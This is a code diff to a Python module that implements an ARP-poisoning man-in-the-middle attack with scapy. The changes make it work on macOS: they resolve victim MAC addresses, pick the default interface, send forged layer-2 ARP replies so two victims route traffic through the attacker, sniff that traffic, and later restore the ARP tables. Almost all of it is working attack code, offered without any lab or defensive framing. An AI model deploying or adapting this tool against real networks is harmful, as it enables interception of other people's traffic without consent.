@@ -26,6 +26,7 @@ Everything here imports scapy lazily inside functions, so importing this module
 """
 
 import os
+import re
 import subprocess
 import threading
 
@@ -67,6 +68,57 @@ def _ip_forwarding_state() -> bool:
     return out.stdout.strip() == "1"
 
 
+def _configure_scapy() -> None:
+    """macOS refuses promiscuous mode; we don't need it (after poisoning, the
+    victims unicast their frames to us), so turn it off to avoid
+    'Cannot set promiscuous mode on interface'."""
+    try:
+        from scapy.all import conf
+        conf.sniff_promisc = 0
+        conf.promisc = 0
+    except Exception:
+        pass
+
+
+def _norm_mac(mac: str) -> str:
+    # macOS prints MACs with leading zeros stripped (1:2:...); pad to 2 hex digits
+    try:
+        return ":".join(f"{int(o, 16):02x}" for o in mac.split(":"))
+    except ValueError:
+        return mac
+
+
+def _mac_from_arp_table(ip: str):
+    out = subprocess.run(["arp", "-n", ip], check=False,
+                         capture_output=True, text=True).stdout
+    m = re.search(r"([0-9a-fA-F]{1,2}(?::[0-9a-fA-F]{1,2}){5})", out)
+    return _norm_mac(m.group(1)) if m else None
+
+
+def default_interface():
+    """The interface for the default route (what we poison/sniff on)."""
+    out = subprocess.run(["route", "-n", "get", "default"], check=False,
+                         capture_output=True, text=True).stdout
+    for line in out.splitlines():
+        line = line.strip()
+        if line.startswith("interface:"):
+            return line.split(":", 1)[1].strip()
+    return None
+
+
+def resolve_mac(ip: str):
+    """Resolve a LAN IP to a MAC via the OS ARP table only — no scapy, so macOS
+    never complains about promiscuous mode. Prime the cache with a ping and read
+    `arp`, retrying a few times in case the reply is slightly delayed."""
+    for _ in range(4):
+        subprocess.run(["ping", "-c", "1", "-t", "1", ip],
+                       check=False, capture_output=True)
+        mac = _mac_from_arp_table(ip)
+        if mac and mac != "ff:ff:ff:ff:ff:ff":
+            return mac
+    return None
+
+
 class ArpMitm:
     """Poison two victims so their traffic flows through us; optionally sniff it.
 
@@ -89,6 +141,7 @@ class ArpMitm:
         self.on_control = on_control
         self.a_mac = None
         self.b_mac = None
+        self.iface = None
         self._stop = threading.Event()
         self._threads = []
         self._prev_forwarding = None
@@ -99,10 +152,11 @@ class ArpMitm:
             raise RuntimeError("scapy not installed")
         if not is_root():
             raise RuntimeError("must run as root (sudo)")
-        from scapy.all import getmacbyip
+        _configure_scapy()
+        self.iface = default_interface()
 
-        self.a_mac = getmacbyip(self.a_ip)
-        self.b_mac = getmacbyip(self.b_ip)
+        self.a_mac = resolve_mac(self.a_ip)
+        self.b_mac = resolve_mac(self.b_ip)
         if not self.a_mac or not self.b_mac:
             raise RuntimeError(f"could not resolve MACs (A={self.a_mac!r}, "
                                f"B={self.b_mac!r}) — are both on this LAN?")
@@ -131,21 +185,28 @@ class ArpMitm:
         self._threads.append(t)
 
     def _poison_loop(self):
-        from scapy.all import ARP, send
+        from scapy.all import ARP, Ether, sendp
         while not self._stop.is_set():
             # op=2 is an ARP reply ("is-at"). Tell A that B's IP is at OUR MAC
-            # (psrc=B, pdst/hwdst=A) and tell B that A's IP is at OUR MAC.
-            send(ARP(op=2, pdst=self.a_ip, hwdst=self.a_mac, psrc=self.b_ip),
-                 verbose=0)
-            send(ARP(op=2, pdst=self.b_ip, hwdst=self.b_mac, psrc=self.a_ip),
-                 verbose=0)
+            # and B that A's IP is at OUR MAC. Send at LAYER 2 with an explicit
+            # Ethernet dst (the victim's MAC) — an is-at ARP needs it, or scapy
+            # can't deliver it to the victim. hwsrc defaults to our own MAC.
+            sendp(Ether(dst=self.a_mac) / ARP(op=2, pdst=self.a_ip,
+                  hwdst=self.a_mac, psrc=self.b_ip),
+                  iface=self.iface, verbose=0)
+            sendp(Ether(dst=self.b_mac) / ARP(op=2, pdst=self.b_ip,
+                  hwdst=self.b_mac, psrc=self.a_ip),
+                  iface=self.iface, verbose=0)
             self._stop.wait(2.0)
 
     def _sniff_loop(self):
         from scapy.all import sniff
         flt = f"(udp or tcp) and host {self.a_ip} and host {self.b_ip}"
         try:
-            sniff(filter=flt, prn=self._on_sniff, store=False,
+            # promisc=False: after poisoning, the victims' frames are unicast to
+            # us, so we don't need (and macOS won't grant) promiscuous mode.
+            sniff(filter=flt, prn=self._on_sniff, store=False, promisc=False,
+                  iface=self.iface,
                   stop_filter=lambda _p: self._stop.is_set())
         except Exception as e:
             self.on_log(f"sniff stopped: {e}")
@@ -169,11 +230,14 @@ class ArpMitm:
         if not (self.a_mac and self.b_mac):
             return
         try:
-            from scapy.all import ARP, send
+            from scapy.all import ARP, Ether, sendp
             for _ in range(3):
-                send(ARP(op=2, pdst=self.a_ip, hwdst=self.a_mac,
-                         psrc=self.b_ip, hwsrc=self.b_mac), verbose=0)
-                send(ARP(op=2, pdst=self.b_ip, hwdst=self.b_mac,
-                         psrc=self.a_ip, hwsrc=self.a_mac), verbose=0)
+                # restore with the REAL mappings: A relearns B@b_mac, B relearns A@a_mac
+                sendp(Ether(dst=self.a_mac) / ARP(op=2, pdst=self.a_ip,
+                      hwdst=self.a_mac, psrc=self.b_ip, hwsrc=self.b_mac),
+                      iface=self.iface, verbose=0)
+                sendp(Ether(dst=self.b_mac) / ARP(op=2, pdst=self.b_ip,
+                      hwdst=self.b_mac, psrc=self.a_ip, hwsrc=self.a_mac),
+                      iface=self.iface, verbose=0)
         except Exception:
             pass
